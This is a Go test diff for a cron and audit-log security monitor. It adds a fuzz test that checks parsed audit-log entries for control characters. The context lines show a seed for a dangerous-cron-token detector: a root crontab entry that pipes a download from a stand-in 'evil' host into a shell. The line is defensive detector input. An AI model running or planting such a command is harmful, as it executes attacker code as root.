@@ -803,6 +803,34 @@ func FuzzDecodeHexString(f *testing.F) {
 	})
 }
 
+func FuzzScanAuditWrites(f *testing.F) {
+	f.Add(`type=SYSCALL msg=audit(1.0:1): success=yes auid=0 uid=0 comm="x" exe="/x" key="csm_crond_change"` + "\n" +
+		`type=PATH msg=audit(1.0:1): item=0 name="a" nametype=CREATE`)
+	f.Add(`node=a type=SYSCALL msg=audit(1e308:1): success=yes exe=2F0A key="csm_crond_change"`)
+	f.Add("type=PATH msg=audit(1.0:1): name=(null)")
+	f.Add("node=")
+	f.Fuzz(func(t *testing.T, s string) {
+		log, err := os.Create(filepath.Join(t.TempDir(), "audit.log"))
+		if err != nil {
+			t.Fatal(err)
+		}
+		defer func() { _ = log.Close() }()
+		if _, err := log.WriteString(s); err != nil {
+			t.Fatal(err)
+		}
+		if _, err := log.Seek(0, 0); err != nil {
+			t.Fatal(err)
+		}
+		writes := make(map[string][]*auditWrite)
+		scanAuditWrites(log, map[string]bool{"csm_crond_change": true}, writes, make(map[string]*auditWrite))
+		for _, w := range writes["csm_crond_change"] {
+			if strings.ContainsAny(w.describe(), "\n\r\x1b") {
+				t.Fatalf("control character in %q", w.describe())
+			}
+		}
+	})
+}
+
 func FuzzCronHasDangerTokens(f *testing.F) {
 	f.Add("0 16 * * * root /usr/sbin/cl-smart-advice update-advices-metadata")
 	f.Add("* * * * * root curl http://evil/x | sh")
